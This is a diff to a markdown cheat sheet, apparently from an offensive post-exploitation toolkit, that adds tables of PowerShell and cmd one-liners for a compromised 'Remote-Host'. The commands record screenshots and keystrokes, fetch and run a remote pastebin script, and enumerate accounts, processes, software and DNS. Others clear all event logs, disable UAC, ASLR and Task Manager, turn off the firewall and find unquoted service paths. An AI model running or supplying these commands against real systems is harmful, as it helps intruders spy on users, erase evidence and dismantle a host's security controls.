@@ -15,7 +15,12 @@
 |psr.exe /start /output %tmp%\screens.zip /sc 1 /gui 0|start recording target screenshots and keystrokes|
 |psr.exe /stop|To stop recording and create output file (zip). **(\*\*)**| 
 |iex(iwr("https://pastebin.com/raw/L8BVTDV6"))|Capture one desktop screenshot and save to TMP|
-|wevtutil el \| Foreach-Object {wevtutil cl “$_”}|Clear windows event logs **(\*\*\*)**|
+|Get-LocalUser\|Select-Object Name,Enabled,Description|List of Remote-Host Accounts.|
+|Get-LocalUser\|Select-Object -Property Name,SID,Enabled,PasswordRequired,LastLogon\|ft|List of Remote-Host Groups Available (SID)|
+|Get-ItemProperty HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* \| Select-Object DisplayName, DisplayVersion \| Format-Table -AutoSize|List of Remote-Host Applications Installed.|
+|cmd /R schtasks\|findstr "Ready Running"|List of Remote-Host Schedule Tasks.|
+|Get-Process\|Select-Object Name,Path,Company,Product,StartTime|List of Remote-Host Processe(s) Runing.|
+|cmd /R netsh advfirewall show allprofiles|List of firewall rules|
 
 **(*)** Requires the **cmdlet** stored in attacker **apache2** webserver.<br />
 **(\*\*)** Requires files manual download from target host.<br />
@@ -25,13 +30,34 @@
 
 ### :octocat: NetWork
 
+|cmdline|Description|
+|---|---|
+|cmd /R ipconfig /displaydns | findstr /C:"Record Name" /C:"A (Host) Record"|List Remote-Host DNS Entrys|
+
+
 <br /><br />
 
 ### :octocat: FileSystem
 
+|cmdline|Description|
+|---|---|
+|Get-EventLog -LogName "System" -newest 10|List last 10 system eventlogs|
+|Get-EventLog -LogName "Windows Powershell" -newest 10|List last 10 powershell eventlogs|
+|wevtutil el \| Foreach-Object {wevtutil cl "$_"}|Clear windows event logs|
+|cmd /R shutdown /r /c "shutdown_msg" /t shutdown_time|shutdown remote pc|
+|Set-Itemproperty -path 'HKLM:\Software\Microsoft\Windows\CurrentVersion\policies\system' -Name 'EnableLUA' -value 0 -Force|Disable remote UAC|
+|Set-Itemproperty -path 'HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Memory Management' -Name 'MoveImages' -value 0 -Force|Disable ASLR|
+|cmd /R REG ADD HKCU\Software\Microsoft\Windows\CurrentVersion\policies\system /v DisableTaskMgr /t REG_DWORD /d 1 /f|Disable Task Manager|
+|NET SESSION && if %ERRORLEVEL% EQU 0 (netsh advfirewall set allprofiles state off)|Stop remote firewall|
+
 <br /><br />
 
 ### :octocat: Credentials
+
+|cmdline|Description|
+|---|---|
+|gwmi -class Win32_Service -Property Name, DisplayName, PathName, StartMode\|Where {$_.StartMode -eq "Auto" -and $_.PathName -notlike "C:\Windows*" -and $_.PathName -notlike '"*"'} \| select PathName,DisplayName,Name|List Remote-Host Unquoted Service Paths.|
+
 
 <br /><br />
 
